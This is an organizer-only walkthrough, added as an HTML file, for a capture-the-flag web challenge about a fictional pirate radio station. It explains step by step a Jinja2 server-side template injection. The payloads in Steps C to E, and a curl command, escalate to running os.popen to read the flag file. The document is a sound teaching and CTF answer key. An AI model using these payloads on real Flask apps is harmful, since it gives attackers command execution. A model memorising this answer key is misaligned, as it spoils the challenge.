@@ -1,0 +1,484 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Vice Signal 99.6 — Dead Air — Walkthrough</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@500;700;900&family=Share+Tech+Mono&display=swap');
+
+* { box-sizing: border-box; }
+
+:root {
+  --cyan: #00e8f5;
+  --pink: #ff2fd6;
+  --bg: #0a0014;
+  --bg2: #150224;
+  --text: #d9d3e8;
+  --dim: #8f7fb5;
+}
+
+html, body {
+  margin: 0;
+  padding: 0;
+  background: var(--bg);
+  color: var(--text);
+  font-family: 'Share Tech Mono', monospace;
+  font-size: 11.5pt;
+  line-height: 1.55;
+}
+
+.page {
+  page-break-after: always;
+  padding: 50px 56px 60px;
+  min-height: 740px;
+  position: relative;
+  background: radial-gradient(circle at 15% 0%, #280041 0%, var(--bg) 60%);
+}
+.page:last-child { page-break-after: auto; }
+
+.page-footer {
+  position: absolute;
+  bottom: 22px;
+  left: 56px;
+  right: 56px;
+  display: flex;
+  justify-content: space-between;
+  font-size: 8.5pt;
+  color: var(--dim);
+  border-top: 1px solid rgba(0,232,245,0.25);
+  padding-top: 6px;
+  letter-spacing: .05em;
+}
+
+h1, h2, h3 {
+  font-family: 'Orbitron', sans-serif;
+  margin: 0 0 .5em 0;
+}
+
+/* ---------- COVER PAGE ---------- */
+.cover {
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  justify-content: center;
+  text-align: center;
+  height: 760px;
+}
+.cover .freq {
+  font-family: 'Orbitron', sans-serif;
+  font-weight: 900;
+  font-size: 70px;
+  color: var(--pink);
+  text-shadow: 0 0 25px var(--pink), 0 0 55px rgba(255,47,214,0.5);
+  letter-spacing: .02em;
+  margin-bottom: 0;
+}
+.cover .station {
+  font-family: 'Orbitron', sans-serif;
+  font-weight: 700;
+  font-size: 30px;
+  color: var(--cyan);
+  text-shadow: 0 0 15px var(--cyan);
+  letter-spacing: .25em;
+  margin-top: -6px;
+}
+.cover .deadair {
+  font-family: 'Orbitron', sans-serif;
+  font-weight: 900;
+  font-size: 46px;
+  color: #fff;
+  text-shadow: 2px 0 var(--cyan), -2px 0 var(--pink);
+  margin-top: 28px;
+}
+.cover .subtitle {
+  color: var(--dim);
+  font-size: 13pt;
+  margin-top: 10px;
+  letter-spacing: .08em;
+}
+.cover .stamp {
+  margin-top: 46px;
+  border: 2px solid var(--pink);
+  color: var(--pink);
+  font-family: 'Orbitron', sans-serif;
+  font-weight: 700;
+  letter-spacing: .25em;
+  padding: 10px 26px;
+  font-size: 11pt;
+  transform: rotate(-3deg);
+  box-shadow: 0 0 20px rgba(255,47,214,0.3);
+}
+.cover .meta {
+  margin-top: 56px;
+  display: flex;
+  gap: 28px;
+  font-size: 9.5pt;
+  color: var(--cyan);
+  letter-spacing: .08em;
+}
+.cover .meta span b { color: #fff; }
+.cover .scanline-note {
+  position: absolute;
+  bottom: 40px;
+  color: var(--dim);
+  font-size: 8.5pt;
+  letter-spacing: .1em;
+}
+
+/* ---------- SECTION HEADERS ---------- */
+.section-tag {
+  display: inline-block;
+  font-family: 'Orbitron', sans-serif;
+  font-size: 10pt;
+  color: #000;
+  background: var(--pink);
+  padding: 3px 12px;
+  letter-spacing: .15em;
+  margin-bottom: 14px;
+}
+h1.section-title {
+  color: var(--cyan);
+  text-shadow: 0 0 10px rgba(0,232,245,0.5);
+  font-size: 22pt;
+  border-bottom: 1px solid rgba(0,232,245,0.3);
+  padding-bottom: 10px;
+}
+h2.step {
+  color: #fff;
+  font-size: 15pt;
+  margin-top: 26px;
+  display: flex;
+  align-items: center;
+  gap: 10px;
+}
+h2.step .letter {
+  color: var(--bg);
+  background: var(--cyan);
+  font-weight: 900;
+  width: 30px;
+  height: 30px;
+  border-radius: 50%;
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 13pt;
+  box-shadow: 0 0 12px rgba(0,232,245,0.5);
+}
+
+p { color: var(--text); }
+em.flavor { color: var(--dim); font-style: italic; }
+strong { color: #fff; }
+code {
+  background: #1b0330;
+  color: var(--cyan);
+  padding: 1px 5px;
+  border-radius: 3px;
+  font-size: 10pt;
+}
+
+.log-block, .code-block {
+  background: #000;
+  border: 1px solid rgba(0,232,245,0.35);
+  border-radius: 6px;
+  padding: 14px 16px;
+  margin: 14px 0;
+  overflow-wrap: break-word;
+  white-space: pre-wrap;
+  font-size: 9.5pt;
+  color: #8fe8ff;
+}
+.code-block { color: #ffd1f5; border-color: rgba(255,47,214,0.4); }
+.code-block .tag { color: var(--pink); }
+
+.callout {
+  border-left: 3px solid var(--pink);
+  background: rgba(255,47,214,0.06);
+  padding: 10px 16px;
+  margin: 16px 0;
+  font-size: 10.5pt;
+}
+.callout.cyan { border-left-color: var(--cyan); background: rgba(0,232,245,0.06); }
+
+ul { padding-left: 20px; }
+li { margin-bottom: 6px; }
+
+.flag-box {
+  margin-top: 30px;
+  text-align: center;
+  border: 2px dashed var(--pink);
+  border-radius: 10px;
+  padding: 28px;
+  background: rgba(255,47,214,0.05);
+}
+.flag-box .label {
+  font-family: 'Orbitron', sans-serif;
+  color: var(--pink);
+  letter-spacing: .2em;
+  font-size: 10pt;
+  margin-bottom: 10px;
+}
+.flag-box .flag {
+  font-family: 'Share Tech Mono', monospace;
+  font-size: 15pt;
+  color: #fff;
+  text-shadow: 0 0 10px var(--cyan);
+}
+
+.why-list li { margin-bottom: 10px; }
+</style>
+</head>
+<body>
+
+<!-- ============ COVER PAGE ============ -->
+<div class="page cover">
+  <div class="freq">99.6</div>
+  <div class="station">VICE SIGNAL</div>
+  <div class="deadair">DEAD AIR</div>
+  <div class="subtitle">Full A-to-Z Solve Walkthrough</div>
+  <div class="stamp">ORGANIZER ONLY</div>
+  <div class="meta">
+    <span>CATEGORY: <b>Web Exploitation</b></span>
+    <span>DIFFICULTY: <b>Medium</b></span>
+    <span>POINTS: <b>400</b></span>
+  </div>
+  <div class="scanline-note">Transmission archived &middot; Leonida &middot; 2026</div>
+</div>
+
+<!-- ============ THE SCENE ============ -->
+<div class="page">
+  <div class="section-tag">PROLOGUE</div>
+  <h1 class="section-title">The Scene</h1>
+  <p>It's 2026. Somewhere in the sprawl of Leonida, an unlicensed transmitter on
+  <strong>99.6&nbsp;MHz</strong> has been keeping half of Vice City up at night
+  for months. Nobody's ever seen the DJ. Nobody knows where the antenna
+  actually is. Everybody calls them <strong>Ghostwave</strong>.</p>
+
+  <p>Tonight the feed cuts out mid-sentence. The website's still up, the
+  schedule still ticks over, the DJ message wall is still taking submissions
+  &mdash; but the actual broadcast is gone. Dead air.</p>
+
+  <p>You've been brought in to find out what happened to the signal, and to
+  pull whatever's left of the last transmission back out of the wreckage.</p>
+
+  <div class="callout cyan">
+    This walkthrough follows the intended solve path exactly as a player
+    would discover it &mdash; reconnaissance first, then the exploit. Nothing
+    here skips ahead of what the challenge actually teaches.
+  </div>
+
+  <div class="page-footer"><span>VICE SIGNAL 99.6 — DEAD AIR · Walkthrough</span><span>Organizer-only — do not distribute</span></div>
+</div>
+
+<!-- ============ STEP A ============ -->
+<div class="page">
+  <h2 class="step"><span class="letter">A</span> First Contact: Reading the Room</h2>
+  <p>Load <code>http://localhost:5000/</code>. The on-air badge says
+  <strong>DEAD AIR</strong>, and the radio screen just loops "Signal
+  unavailable. Retrying...". That's atmosphere, not a bug &mdash; don't waste
+  time trying to "fix" the player.</p>
+
+  <p>The real work starts in the nav bar. A real investigator doesn't just
+  stare at the homepage; they walk every page of the site first:</p>
+
+  <ul>
+    <li><code>/schedule</code> &mdash; a normal broadcast schedule. One row
+      stands out: a <strong>00:30 "Dead Air Block"</strong> with
+      <code>DJ: UNKNOWN</code>, flagged as scheduled but never aired.</li>
+    <li><code>/dj-messages</code> &mdash; a public guestbook. Normal form,
+      normal behavior. <em class="flavor">(A deliberate decoy &mdash; a
+      plausible-looking input feature that is not the vulnerable one.)</em></li>
+    <li><code>/transmission/preview</code> &mdash; an "internal engineering
+      tool" for previewing how a ticker caption will look before it airs.</li>
+    <li><code>/diagnostics</code> &mdash; a raw engineering log.</li>
+  </ul>
+
+  <p>Two pages (<code>preview</code>, <code>diagnostics</code>) clearly don't
+  belong on a public marketing site for a radio station. That's the signal,
+  so to speak, that narrows the investigation down.</p>
+
+  <div class="page-footer"><span>VICE SIGNAL 99.6 — DEAD AIR · Walkthrough</span><span>Step A</span></div>
+</div>
+
+<!-- ============ STEP B ============ -->
+<div class="page">
+  <h2 class="step"><span class="letter">B</span> Reading the Diagnostics Log Like an Incident Report</h2>
+  <p><code>/diagnostics</code> is written as a terse ops log, exactly like
+  something an engineer would leave behind after a bad night:</p>
+
+  <div class="log-block">[22:59:58] transmitter heartbeat OK
+[23:00:01] scheduler: queued block "Dead Air Block" (TX-0996-GHOSTWAVE)
+[23:00:02] caption-engine: rendering caption via /transmission/preview
+[23:00:02] caption-engine: template render completed in 4ms
+[23:00:03] transmitter: signal lost mid-broadcast
+[23:00:03] scheduler: fallback to static loop
+[23:00:04] note (engineer): preview tool renders raw caption text server-side,
+           same engine used by the live ticker. remember -- unescaped tags
+           pass straight into the template. do NOT paste untrusted captions
+           into prod until this is patched.
+[23:00:09] archive: transmission TX-0996-GHOSTWAVE written to disk, awaiting recovery</div>
+
+  <p>Three facts fall out of this, and all three matter:</p>
+  <ul>
+    <li>The outage is tied to the <strong>caption engine behind
+      <code>/transmission/preview</code></strong>.</li>
+    <li>That engine <strong>renders raw caption text server-side through a
+      template</strong>, and an engineer already flagged that unescaped tags
+      flow straight into it &mdash; a plain-language description of a
+      template-injection bug, without ever saying "Jinja2" or "SSTI" out
+      loud.</li>
+    <li>The missing transmission (<code>TX-0996-GHOSTWAVE</code>) was
+      <strong>archived to disk</strong>, not served over the network. The
+      goal isn't "find a hidden HTTP endpoint" &mdash; it's "get the engine
+      to read a file for you."</li>
+  </ul>
+
+  <div class="callout">
+    This is the whole investigation in miniature: observe behavior, read the
+    log like evidence, and let it point you at a feature rather than
+    guessing blindly at exploits.
+  </div>
+
+  <div class="page-footer"><span>VICE SIGNAL 99.6 — DEAD AIR · Walkthrough</span><span>Step B</span></div>
+</div>
+
+<!-- ============ STEP C ============ -->
+<div class="page">
+  <h2 class="step"><span class="letter">C</span> Confirming the Caption Engine Actually Evaluates Input</h2>
+  <p>Open <code>/transmission/preview</code>. The UI says it "supports basic
+  text styling only" and that unrecognized tags are rejected. Don't trust a
+  feature's own marketing copy &mdash; test it.</p>
+
+  <p>Submit the most boring, classic SSTI probe there is:</p>
+  <div class="code-block">{{ 7*7 }}</div>
+
+  <p>The rendered ticker preview shows <strong>49</strong>, not the literal
+  text <code>{{ 7*7 }}</code>. That one request proves the caption isn't
+  being HTML-escaped and displayed &mdash; it's being evaluated as a template
+  expression on the server, using Jinja2 (confirmed by the stack: Flask +
+  Jinja2 + <code>render_template_string</code>). This is <strong>Server-Side
+  Template Injection</strong>.</p>
+
+  <div class="callout cyan">
+    At this point you have <em>expression evaluation</em>, not yet
+    <em>file access</em> or <em>command execution</em>. The next step is
+    escalating.
+  </div>
+
+  <div class="page-footer"><span>VICE SIGNAL 99.6 — DEAD AIR · Walkthrough</span><span>Step C</span></div>
+</div>
+
+<!-- ============ STEP D ============ -->
+<div class="page">
+  <h2 class="step"><span class="letter">D</span> Escalating: From "Evaluate an Expression" to "Run a Command"</h2>
+  <p>The textbook Jinja2 SSTI escalation walks the Python object graph from
+  any string literal, through <code>__class__</code> / <code>__mro__</code> /
+  <code>__subclasses__()</code>, to find a class that gives you code
+  execution &mdash; classically <code>subprocess.Popen</code>.</p>
+
+  <p>Try enumerating what's loaded:</p>
+  <div class="code-block">{{ ''.__class__.__mro__[1].__subclasses__() }}</div>
+
+  <p>This returns a long list of classes currently loaded in the Python
+  process. If you specifically go hunting for <code>Popen</code> here, you
+  won't find it &mdash; <strong>this application never imports
+  <code>subprocess</code></strong>, so that class simply isn't loaded into
+  memory, and the textbook payload (the one copy-pasted from most SSTI
+  cheat sheets) fails silently.</p>
+
+  <div class="callout">
+    This is the deliberate "medium" step: a player who only knows the canned
+    payload gets stuck here and has to actually reason about <em>why</em>
+    it isn't working.
+  </div>
+
+  <p>The fix is to stop looking for a specific class name and instead search
+  by <strong>capability</strong>. Any class whose <code>__init__</code> lives
+  in a module that itself imported <code>os</code> will have an
+  <code>os</code> reference sitting in <code>__init__.__globals__</code>.
+  Walk the subclass list and filter on that instead of guessing names:</p>
+
+  <div class="code-block">{% for c in ''.__class__.__mro__[1].__subclasses__() %}
+  {% if 'os' in c.__init__.__globals__ %}{{ c.__module__ }}.{{ c.__name__ }}|{% endif %}
+{% endfor %}</div>
+
+  <p>Submitted as the caption, this prints a pipe-separated list of
+  module-qualified class names &mdash; dozens of them, pulled from Flask,
+  Jinja2, <code>logging</code>, <code>zipfile</code>, <code>click</code>,
+  etc. One of the simplest, most reliable picks on a stock Flask+Jinja2 app
+  is <strong>jinja2.utils.Cycler</strong> &mdash; it's guaranteed to be
+  loaded because the application itself uses Jinja2.</p>
+
+  <div class="page-footer"><span>VICE SIGNAL 99.6 — DEAD AIR · Walkthrough</span><span>Step D</span></div>
+</div>
+
+<!-- ============ STEP E ============ -->
+<div class="page">
+  <h2 class="step"><span class="letter">E</span> Dead Air: Recovering the Transmission</h2>
+  <p>With a usable class in hand, pull the <code>os</code> module straight
+  out of its <code>__init__.__globals__</code> dict and call
+  <code>os.popen()</code> on it directly &mdash; no <code>subprocess.Popen</code>
+  required at all:</p>
+
+  <div class="code-block"><span class="tag">{% for c in ''.__class__.__mro__[1].__subclasses__() %}</span>
+  <span class="tag">{% if c.__name__ == 'Cycler' %}</span>
+    {{ c.__init__.__globals__['os'].popen('cat challenge/flag.txt').read() }}
+  <span class="tag">{% endif %}</span>
+<span class="tag">{% endfor %}</span></div>
+
+  <p>Submit that whole block as the <code>caption</code> field of a
+  <code>POST /transmission/preview</code>. The "ON-AIR TICKER PREVIEW" box
+  renders the contents of <code>challenge/flag.txt</code> &mdash; the
+  archived transmission the diagnostics log mentioned, finally recovered.</p>
+
+  <h3 style="color: var(--cyan); margin-top: 22px;">Reproducing it with curl</h3>
+  <div class="log-block">curl -s -X POST http://localhost:5000/transmission/preview \
+  --data-urlencode "caption={% for c in ''.__class__.__mro__[1].__subclasses__() %}{% if c.__name__ == 'Cycler' %}{{ c.__init__.__globals__['os'].popen('cat challenge/flag.txt').read() }}{% endif %}{% endfor %}"</div>
+
+  <h3 style="color: var(--cyan); margin-top: 18px;">Reproducing it with the reference solver</h3>
+  <div class="log-block">python walkthrough/solve.py http://localhost:5000</div>
+
+  <div class="flag-box">
+    <div class="label">RECOVERED TRANSMISSION</div>
+    <div class="flag">ARC&#123;dead_air_vice_signal_996_&lt;random-hex&gt;&#125;</div>
+  </div>
+  <p style="text-align:center; margin-top: 10px;"><em class="flavor">The exact suffix is a random token generated per-deployment with
+  <code>secrets.token_hex</code>, set via <code>CTF_FLAG</code> in
+  <code>challenge/.env</code> at build time.</em></p>
+
+  <div class="page-footer"><span>VICE SIGNAL 99.6 — DEAD AIR · Walkthrough</span><span>Step E</span></div>
+</div>
+
+<!-- ============ WHY MEDIUM ============ -->
+<div class="page">
+  <div class="section-tag">POST-MORTEM</div>
+  <h1 class="section-title">Why This Is "Medium", Not "Easy"</h1>
+  <ul class="why-list">
+    <li>The vulnerable feature isn't on the homepage path &mdash; it has to
+    be found by actually reading every page, including a decoy input form
+    (<code>/dj-messages</code>) that looks just as promising but isn't
+    exploitable.</li>
+    <li>The diagnostics log gives a <em>behavioral</em> clue ("renders raw
+    caption text server-side&hellip; unescaped tags pass straight into the
+    template"), not a named vulnerability class. The player has to translate
+    that into "try SSTI" themselves.</li>
+    <li>The textbook <code>Popen</code>-subclass payload &mdash; the first
+    thing anyone pastes from an SSTI cheat sheet &mdash; <strong>does not
+    work</strong> here, because <code>subprocess</code> is never imported by
+    the app. Solving it requires understanding <em>why</em> the canned
+    payload failed and pivoting to a globals-search technique instead of
+    just trying more random class names.</li>
+    <li>The flag is never present in any HTTP response, static file, or page
+    source until the exploit actually runs &mdash; there is no shortcut past
+    the SSTI.</li>
+  </ul>
+
+  <div class="callout cyan" style="margin-top: 36px;">
+    End of transmission. Signal recovered. Vice Signal 99.6 is back on air
+    &mdash; for now.
+  </div>
+
+  <div class="page-footer"><span>VICE SIGNAL 99.6 — DEAD AIR · Walkthrough</span><span>End of document</span></div>
+</div>
+
+</body>
+</html>
